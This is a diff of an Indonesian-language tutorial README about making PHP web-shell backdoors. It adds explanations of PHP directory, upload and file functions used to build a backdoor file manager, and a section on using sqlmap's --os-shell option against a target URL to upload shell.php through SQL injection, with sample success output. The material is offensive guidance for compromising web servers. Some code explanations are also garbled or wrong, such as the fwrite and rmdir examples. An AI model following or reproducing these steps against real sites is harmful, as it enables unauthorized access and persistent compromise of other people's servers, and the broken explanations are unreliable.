@@ -14,6 +14,23 @@ Dengan memasang backdoor pada server, seorang hacker bisa Memasukan malware ke p
 * Hati-hati dengan software open-source pastikan bahwa software yang Anda gunakan mendapat rating bagus Dan Aman 
 
 ***
+## [x] Materi Cara Membuat Backdoor Tanpa Recorde : 
+* `getcwd()` Fungsi Ini Berguna Untuk Menampilkan Directori Yang Sedang Digunakan Saat Ini `/opt/lampp/htdocs/dashboard/shellbackdoor.1.0/` 
+* `str_replace` adalah fungsi php yang digunakan untuk mengubah isi teks, karakter atau string. X adalah kata atau karakter yang akan diganti `$Directori = str_replace("\\","/", $Directori);`
+* `explode()` adalah sebuah fungsi PHP yang berguna untuk mengubah suatu text atau kalimat yang terdiri dari kata-kata menjadi sebuah array berdasarkan separator atau tanda pemisah pada kalimat tersebut `$Directoris = explode("/", $Directori);`
+* `opendir()` Adalah Fungsi Php yang berguna untuk membuka Direktori `opendir($Directori);`
+* `readdir()` Adalah sebuah Fungsi Php yang berguna untuk Baca entri dari direktori `readdir($Directori);`
+* `closedir()` Kegunaan Fungsi Ini adalah untuk menutup pembukaan direktori `closedir($Directori);`
+*  `move_uploaded_file` adalah fungsi paling utama dalam script upload kita Form yang kita gunakan dalam proses Upload file tidak sama dengan Form yang kita gunakan hanya untuk mengirim Text, akan tetapi kita harus menambahkan fungsi `enctype="multipart/form-data"` supaya file dapat dikenali
+* Pada bagian script PHP, kita bisa melihat beberapa fungsi `$_FILES` yang bisa kita gunakan dalam proses Upload file, diantaranya : `$_FILES['file']['type']` => Fungsi ini digunakan untuk mengetahui jenis file yang di upload
+`$_FILES['file']['name']` => Fungsi ini digunakan untuk mengetahui nama file yang di upload `$_FILES['file']['size']` => Fungsi ini digunakan untuk mengetahui ukuran file yang di upload
+* `filesize` adalah Fungsi Php Untuk Menampilkan Ukuran Size Pada File `filesize($isiDirectori);`
+* `round()` adalah fungsi pembulatan yang menghasilkan bilangan bulat terdekat dari bilangan aslinya. Pada round() angka 0.5 ke atas akan dibulatkan ke atas dan 0.49 akan dibulatkan ke bawah
+* `fwrite()` digunakan untuk menyimpan data file dalam bentuk kesatuan blok. Misal digunakan untuk menyimpan data bertipe float atau data bertipe struct. `fwrite(test.txt);`
+* `rmdir()` digunakan untuk menghapus direktori kosong pada Linux. rmdir merupakan command. [option] merupakan modifier opsional yang mengubah cara kerja command. DirectoryName merupakan direktori yang hendak dihapus `rmdir(test.txt)`
+
+
+***
 ## [x] Shell Backdoor For Metasploit
 * Backdoor Di Metasploit Mengacu Pada Modul Exploit. Ada Tiga Jenis Modul Payload Dalam Metasploit Framework: Singles, Stagers, dan Stages. Jenis-jenis yang berbeda ini memungkinkan untuk banyak fleksibilitas dan dapat berguna di berbagai jenis skenario
 
@@ -142,6 +159,13 @@ Generate Shell Metasploit
 		} die();
 ```
 ***
+### [<] Cara Upload Shell Menggunakan SQLMAP :
+* Tambahkan --os-shell pada akhir command SQLMap
+`sqlmap -u http://DomainTarget.com/index.php?id=21 -D Database --os-shell`
+SQLMap akan memberi kita pilihan, bahasa apa yang disupport oleh web server tersebut. 
+Silahkan Kalian Pilih Sesuai Bahasa Pemrograman Web server Target .
+* `[INFO] the file stager has been successfully uploaded on 'C:/xampp/htdocs/' - http://DomainTarget.com:80/shell.php` SQLMap sukses mengupload backdoor. Sekarang kita buka file yang telah diupload.
+
 ## [x] Generate Shell Metasploit
 ```
 Metasploit Listeners
